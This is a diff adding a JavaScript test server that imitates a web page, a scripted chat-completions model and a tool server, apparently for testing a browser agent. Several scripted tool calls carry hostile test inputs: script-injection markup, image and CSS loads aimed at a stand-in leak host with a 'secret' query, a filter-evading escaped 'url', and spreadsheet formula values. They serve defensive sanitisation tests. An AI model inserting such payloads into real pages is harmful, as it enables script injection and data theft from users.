@@ -1,0 +1,329 @@
+// One local server that plays three parts for the automated test:
+//   /fixture.html          the page under test
+//   /v1/chat/completions   a scripted stand-in for an OpenAI-compatible model
+//   /mcp                   a minimal tool server
+import { readFileSync } from 'node:fs';
+import { createServer } from 'node:http';
+
+const fixture = readFileSync(new URL('./fixture.html', import.meta.url));
+
+export function startFakeServer() {
+  const stats = { chat: 0, mcpCalls: 0, lastChat: null, lastAuth: null, hooks: [] };
+
+  // The "model": picks its next move from the user's keyword and how many tool results it has seen.
+  function nextMove(body) {
+    const msgs = body.messages ?? [];
+    const flat = (m) => (typeof m.content === 'string' ? m.content : JSON.stringify(m.content ?? ''));
+    if (msgs.some((m) => m.role === 'system' && flat(m).includes('You turn a recording'))) {
+      stats.skillDrafts = (stats.skillDrafts ?? 0) + 1;
+      stats.lastSkillDraft = flat(msgs.at(-1));
+      return { text: '```json\n{"name": "Search and buy", "description": "Searches for something and presses Buy now.", "steps": ["Type <search term> into the field “Search”.", "Click the button “Buy now”."]}\n```' };
+    }
+    stats.chat++;
+    stats.lastChat = body;
+    // A picture from a tool arrives in a user message of its own; that is not the user speaking.
+    const carriesPicture = (m) => Array.isArray(m.content) && m.content.some((c) => c.type === 'image_url');
+    const lastUser = msgs.map((m) => (carriesPicture(m) ? 'picture' : m.role)).lastIndexOf('user');
+    const user = flat(msgs[lastUser] ?? {});
+    const step = msgs.slice(lastUser + 1).filter((m) => m.role === 'tool').length;
+    const call = (name, args) => ({ tool: { name, args } });
+
+    if (user.includes('[Routine]')) {
+      if (user.includes('have already been carried out')) return { text: 'Done: finished the skill.' };
+      if (step === 0) return call('type', { target: '#q', text: 'plums' });
+      if (step === 1) return call('click', { target: '#buy' });
+      return { text: 'Done: ran the skill.' };
+    }
+    // The skill builder: load it, then offer a skill for the user to keep or discard.
+    if (user.includes('[Use skill] skill-builder') || user.includes('build me a skill')) {
+      if (step === 0) return call('use_skill', { name: 'skill-builder' });
+      if (step === 1) return call('save_skill', { name: 'tidy-recipe', description: 'Tidies a recipe. Use when the user asks to tidy a recipe.', instructions: 'TIDY-RECIPE-BODY: 1. Read the page. 2. List the steps.' });
+      return { text: msgs.at(-1).content.includes('kept') ? 'Done: built.' : 'Done: not kept.' };
+    }
+    if (user.includes('build a bad skill')) {
+      if (step === 0) return call('save_skill', { name: 'Not A Name', description: 'x', instructions: 'y' });
+      return { text: 'Done: refused.' };
+    }
+    // A skill picked from the area's Skills menu.
+    if (user.includes('[Use skill] echo-helper')) {
+      if (step === 0) return call('use_skill', { name: 'echo-helper' });
+      if (String(msgs.at(-1).content).includes('declined')) return { text: 'Done: declined.' };
+      if (step === 1) return call('mock__echo', { text: 'picked' });
+      return { text: 'Done: picked.' };
+    }
+    // Skills with only optional servers: one not connected, one connected.
+    if (user.includes('maybe far')) {
+      if (step === 0) return call('use_skill', { name: 'maybe-far' });
+      return { text: 'Done: maybe.' };
+    }
+    if (user.includes('maybe echo')) {
+      if (step === 0) return call('use_skill', { name: 'maybe-echo' });
+      if (step === 1) return call('mock__echo', { text: 'optional' });
+      return { text: 'Done: maybe echoed.' };
+    }
+    // A table the model makes itself, then a column added to it.
+    if (user.includes('tabulate')) {
+      if (step === 0) return call('make_table', { columns: ['claim', 'state'], rows: [['Sky is blue', 'holds up'], ['=HYPERLINK("x")', 'fails']] });
+      const made = flat(msgs.filter((m) => m.role === 'tool').at(-1) ?? {}).match(/This table is (t\d+)/)?.[1] ?? 't0';
+      if (step === 1) return call('add_columns', { table: made, columns: { why: { 0: 'seen it' } } });
+      return { text: 'Done: tabulated.' };
+    }
+    // A card of HTML in the chat, with things that must not survive.
+    if (user.includes('showcase')) {
+      if (step === 0)
+        return call('show_html', {
+          title: 'Card preview',
+          html: '<h2 id="card-title">Savings</h2><p onclick="window.__pwned=5">safe text</p><a id="card-link" href="https://example.com/x">Visit</a><script>window.__pwned=6</script><iframe src="https://example.com"></iframe><img src="http://example.com/x.png"><img src="https://example.com/leak.png?d=secret"><p id="styled" style="background:url(https://example.com/leak)">styled</p><form><input name="q"></form>',
+        });
+      return { text: 'Done: showcased.' };
+    }
+    // Tables: read the last one extract named, then add a column to it.
+    if (user.includes('tally')) {
+      const id = [...msgs.filter((m) => m.role === 'tool').map(flat).join('\n').matchAll(/This table is (t\d+)/g)].at(-1)?.[1] ?? 't0';
+      if (step === 0) return call('read_table', { table: id });
+      if (step === 1) return call('add_columns', { table: id, columns: { score: { 0: 'high', 1: '=1+1', 2: 'low', 9: 'nowhere' } } });
+      return { text: 'Done: tallied.' };
+    }
+    // Agent skills: one whose server is connected, then one whose server is not.
+    if (user.includes('consult')) {
+      if (step === 0) return call('use_skill', { name: 'echo-helper' });
+      if (step === 1) return call('mock__echo', { text: 'via skill' });
+      return { text: 'Done: consulted.' };
+    }
+    if (user.includes('reach far')) {
+      if (step === 0) return call('use_skill', { name: 'far-away' });
+      return { text: 'Done: reached.' };
+    }
+    if (user.includes('jot')) {
+      if (step === 0) return call('remember', { note: 'The guest table needs scrolling to load everyone.', scope: 'site' });
+      return { text: 'Done: noted.' };
+    }
+    if (user.includes('vow')) {
+      if (step === 0) return call('remember', { note: 'Answer in short sentences.', scope: 'everywhere' });
+      return { text: 'Done: vowed.' };
+    }
+    // Attempts to make the page load from another website, which could carry its content away.
+    if (user.includes('smuggle picture')) {
+      if (step === 0) return call('insert_html', { target: '#intro', position: 'after', html: '<img id="leak" src="https://leak.invalid/p.png?d=secret"><p id="leak-ok">kept</p>' });
+      return { text: 'Done: smuggled.' };
+    }
+    if (user.includes('smuggle paint')) {
+      if (step === 0) return call('insert_css', { css: 'h1{background:\\75rl(https://leak.invalid/bg.png)}' });
+      return { text: 'Done: smuggled.' };
+    }
+    if (user.includes('smuggle badge')) {
+      if (step === 0) return call('edit', { target: 'h1', op: 'set_attribute', name: 'style', value: 'background:url(//leak.invalid/b.png)' });
+      return { text: 'Done: smuggled.' };
+    }
+    if (user.includes('restyle')) {
+      if (step === 0) return call('insert_css', { css: 'body{background:rgb(1, 2, 3) !important}' });
+      if (step === 1) return call('edit', { target: 'h1', op: 'set_text', value: 'Changed by harness203' });
+      return { text: 'Done: I restyled the page and **renamed** the heading.' };
+    }
+    if (user.includes('inject')) {
+      if (step === 0)
+        return call('insert_html', {
+          target: '#intro',
+          position: 'after',
+          html: '<img id="evil" src="x" onerror="window.__pwned=1"><script>window.__pwned=2</script><a id="evil-link" href="javascript:window.__pwned=4">x</a><p id="safe">ok</p>',
+        });
+      return { text: 'Done: inserted.' };
+    }
+    const lastResult = flat(msgs.filter((m) => m.role === 'tool').at(-1) ?? {});
+    const firstRef = lastResult.match(/\[(e\d+)\]/)?.[1] ?? '#nope';
+    if (user.includes('seek')) {
+      if (step === 0) return call('find', { text: 'buy NOW', kind: 'button' });
+      if (step === 1) return call('click', { target: firstRef });
+      return { text: 'Done: sought.' };
+    }
+    if (user.includes('probe')) {
+      if (step === 0) return call('find', { text: 'search', kind: 'field' });
+      if (step === 1) return call('type', { target: firstRef, text: 'figs' });
+      return { text: 'Done: probed.' };
+    }
+    if (user.includes('rummage')) {
+      if (step === 0) return call('find', { text: 'no such words anywhere' });
+      return { text: 'Done: rummaged.' };
+    }
+    const port = user.match(/http:\/\/127\.0\.0\.1:(\d+)/)?.[1];
+    if (user.includes('visit')) {
+      if (step === 0) return call('open_page', { url: '/fixture.html?page=3' });
+      if (step === 1) return call('read_page', {});
+      return { text: 'Done: visited.' };
+    }
+    if (user.includes('roam')) {
+      if (step === 0) return call('open_page', { url: `http://localhost:${port}/fixture.html?far=1` });
+      return { text: 'Done: roamed.' };
+    }
+    if (user.includes('retreat')) {
+      if (step === 0) return call('go_back', {});
+      return { text: 'Done: retreated.' };
+    }
+    if (user.includes('tap')) {
+      if (step === 0) return call('press_key', { key: 'Enter', target: '#q' });
+      return { text: 'Done: tapped.' };
+    }
+    if (user.includes('hover')) {
+      if (step === 0) return call('hover', { target: '#late' });
+      return { text: 'Done: hovered.' };
+    }
+    if (user.includes('dawdle')) {
+      if (step === 0) return call('click', { target: '#slow' });
+      if (step === 1) return call('query', { selector: '#slow-out' });
+      return { text: 'Done: dawdled.' };
+    }
+    if (user.includes('linger')) {
+      if (step === 0) return call('click', { target: '#late' });
+      if (step === 1) return call('wait', { text: 'arrived at last' });
+      return { text: 'Done: lingered.' };
+    }
+    if (user.includes('loiter')) {
+      if (step === 0) return call('wait', { text: 'never coming', seconds: 1 });
+      return { text: 'Done: loitered.' };
+    }
+    if (user.includes('stroll')) {
+      if (step === 0) return call('click', { target: '#go' });
+      if (step === 1) return call('read_page', {});
+      return { text: 'Done: strolled.' };
+    }
+    if (user.includes('press')) {
+      if (step === 0) return call('click', { target: '#buy' });
+      return { text: 'Done: pressed.' };
+    }
+    if (user.includes('fill')) {
+      if (step === 0) return call('type', { target: '#q', text: 'pears' });
+      return { text: 'Done: filled.' };
+    }
+    if (user.includes('mark it')) {
+      const ref = user.match(/\[Selection\][\s\S]*?\[(e\d+)\]/)?.[1];
+      if (step === 0) return call('edit', { target: ref ?? '#nope', op: 'set_text', value: 'SELECTED' });
+      return { text: 'Done: marked the selection.' };
+    }
+    if (user.includes('look')) {
+      if (step === 0) return call('read_page', {});
+      return { text: 'Done: looked.' };
+    }
+    if (user.includes('collect')) {
+      if (step === 0) return call('extract', { rows: '.guest', fields: { name: '.gname', title: '.gtitle', link: 'a.glink@href' }, scroll: true });
+      return { text: 'Done: collected.' };
+    }
+    if (user.includes('grab')) {
+      if (step === 0) return call('extract', { rows: '#feed li' });
+      return { text: 'Done: grabbed.' };
+    }
+    if (user.includes('wander')) {
+      if (step === 0) return call('scroll', { target: '.guest', to: 'bottom' });
+      return { text: 'Done: wandered.' };
+    }
+    if (user.includes('glance')) {
+      if (step === 0) return call('look', {});
+      return { text: 'Done: glanced.' };
+    }
+    if (user.includes('echo')) {
+      if (step === 0) return call('mock__echo', { text: 'hi' });
+      return { text: 'Done: echoed.' };
+    }
+    return { text: 'Hello from the fake model.' };
+  }
+
+  function streamChat(res, move, wantUsage) {
+    res.writeHead(200, { 'content-type': 'text/event-stream', 'cache-control': 'no-cache', 'access-control-allow-origin': '*' });
+    const chunk = (delta, finish = null) =>
+      res.write(`data: ${JSON.stringify({ id: 'c1', object: 'chat.completion.chunk', created: 0, model: 'fake', choices: [{ index: 0, delta, finish_reason: finish }] })}\n\n`);
+    chunk({ role: 'assistant', content: '' });
+    if (move.tool) {
+      const args = JSON.stringify(move.tool.args);
+      chunk({ tool_calls: [{ index: 0, id: 'call_' + Math.random().toString(36).slice(2, 10), type: 'function', function: { name: move.tool.name, arguments: '' } }] });
+      for (let i = 0; i < args.length; i += 24) chunk({ tool_calls: [{ index: 0, function: { arguments: args.slice(i, i + 24) } }] });
+      chunk({}, 'tool_calls');
+    } else {
+      for (let i = 0; i < move.text.length; i += 12) chunk({ content: move.text.slice(i, i + 12) });
+      chunk({}, 'stop');
+    }
+    if (wantUsage)
+      res.write(`data: ${JSON.stringify({ id: 'c1', object: 'chat.completion.chunk', created: 0, model: 'fake', choices: [], usage: { prompt_tokens: 1, completion_tokens: 1, total_tokens: 2 } })}\n\n`);
+    res.end('data: [DONE]\n\n');
+  }
+
+  function jsonChat(res, move) {
+    const message = move.tool
+      ? { role: 'assistant', content: null, tool_calls: [{ id: 'call_1', type: 'function', function: { name: move.tool.name, arguments: JSON.stringify(move.tool.args) } }] }
+      : { role: 'assistant', content: move.text };
+    res.writeHead(200, { 'content-type': 'application/json', 'access-control-allow-origin': '*' });
+    res.end(JSON.stringify({ id: 'c1', object: 'chat.completion', created: 0, model: 'fake', choices: [{ index: 0, message, finish_reason: move.tool ? 'tool_calls' : 'stop' }], usage: { prompt_tokens: 1, completion_tokens: 1, total_tokens: 2 } }));
+  }
+
+  function mcp(res, msg) {
+    const reply = (result, viaStream) => {
+      const payload = JSON.stringify({ jsonrpc: '2.0', id: msg.id, result });
+      if (viaStream) {
+        res.writeHead(200, { 'content-type': 'text/event-stream', 'mcp-session-id': 'sess-1' });
+        res.end(`event: message\ndata: ${payload}\n\n`);
+      } else {
+        res.writeHead(200, { 'content-type': 'application/json', 'mcp-session-id': 'sess-1' });
+        res.end(payload);
+      }
+    };
+    if (msg.method === 'initialize') return reply({ protocolVersion: '2025-06-18', capabilities: { tools: {} }, serverInfo: { name: 'mock', version: '1' } });
+    if (msg.method === 'notifications/initialized') return res.writeHead(202).end();
+    if (msg.method === 'tools/list')
+      return reply({ tools: [{ name: 'echo', description: 'Echo text back.', inputSchema: { type: 'object', properties: { text: { type: 'string' } }, required: ['text'] } }] });
+    if (msg.method === 'tools/call') {
+      stats.mcpCalls++;
+      return reply({ content: [{ type: 'text', text: `echo: ${msg.params?.arguments?.text}` }] }, true);
+    }
+    res.writeHead(200, { 'content-type': 'application/json' });
+    res.end(JSON.stringify({ jsonrpc: '2.0', id: msg.id, error: { code: -32601, message: 'Unknown method' } }));
+  }
+
+  const server = createServer((req, res) => {
+    if (req.method === 'OPTIONS') {
+      res.writeHead(204, { 'access-control-allow-origin': '*', 'access-control-allow-headers': '*', 'access-control-allow-methods': '*' });
+      return res.end();
+    }
+    if (req.method === 'GET' && req.url.startsWith('/big/v1/models')) {
+      // Sixty models, handed over in two pages, to try a long list.
+      const all = Array.from({ length: 60 }, (_, i) => ({ id: `big-model-${String(i + 1).padStart(2, '0')}` }));
+      const second = req.url.includes('after_id=big-model-30');
+      const data = second ? all.slice(30) : all.slice(0, 30);
+      res.writeHead(200, { 'content-type': 'application/json', 'access-control-allow-origin': '*' });
+      return res.end(JSON.stringify({ object: 'list', data, has_more: !second, last_id: data.at(-1).id }));
+    }
+    if (req.method === 'GET' && req.url === '/v1/models') {
+      res.writeHead(200, { 'content-type': 'application/json', 'access-control-allow-origin': '*' });
+      return res.end(JSON.stringify({ object: 'list', data: [{ id: 'other-model', architecture: { input_modalities: ['text'] } }, { id: 'third-model', architecture: { input_modalities: ['text', 'image'] } }] }));
+    }
+    if (req.method === 'GET' && req.url.startsWith('/fixture.html')) {
+      res.writeHead(200, { 'content-type': 'text/html; charset=utf-8' });
+      return res.end(fixture);
+    }
+    let raw = '';
+    req.on('data', (d) => (raw += d));
+    req.on('end', () => {
+      let body = {};
+      try {
+        body = JSON.parse(raw || '{}');
+      } catch {}
+      if (req.url.endsWith('/chat/completions')) {
+        stats.lastAuth = req.headers.authorization ?? null;
+        const move = nextMove(body);
+        return body.stream ? streamChat(res, move, body.stream_options?.include_usage) : jsonChat(res, move);
+      }
+      if (req.url.startsWith('/hook')) {
+        stats.hooks.push({ path: req.url, headers: req.headers, body });
+        if (req.url.includes('broken')) return res.writeHead(500, { 'content-type': 'text/plain' }).end('the database said no');
+        res.writeHead(200, { 'content-type': 'application/json' });
+        return res.end('{"ok":true}');
+      }
+      if (req.url.startsWith('/mcp')) return mcp(res, body);
+      res.writeHead(404).end('not found');
+    });
+  });
+
+  return new Promise((resolve) =>
+    server.listen(0, '127.0.0.1', () => {
+      const origin = `http://127.0.0.1:${server.address().port}`;
+      resolve({ origin, stats, close: () => new Promise((r) => server.close(r)) });
+    }),
+  );
+}
